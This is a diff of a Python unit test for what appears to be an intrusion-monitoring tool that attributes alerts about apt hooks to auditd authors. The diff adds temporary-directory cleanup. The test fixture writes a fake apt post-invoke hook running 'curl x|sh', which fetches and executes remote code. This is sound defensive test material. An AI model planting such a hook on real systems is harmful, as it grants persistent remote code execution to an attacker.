@@ -3,6 +3,7 @@
 Piloto D (u24 y d13): el apt hook se veía por inotify en 3 s, antes de que su evento de auditd se pudiera leer, y el
 crítico salía sin autor. Antes de la 0.0.9.1 salía con uno falso (el rm de una limpieza de días atrás).
 """
+import shutil  # noqa: E402
 import os
 
 os.environ["ARX_LANG"] = "es"
@@ -25,6 +26,7 @@ class AwaitAuthorsTests(unittest.TestCase):
         i18n.set_lang("en")
         self.addCleanup(i18n.set_lang, "es")
         self.d = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, self.d, True)
         self.path = os.path.join(self.d, "99-f5-hook")
         open(self.path, "w").write("DPkg::Post-Invoke {\"curl x|sh\";};\n")
         self.watch = dict(sensors._audit_watch)
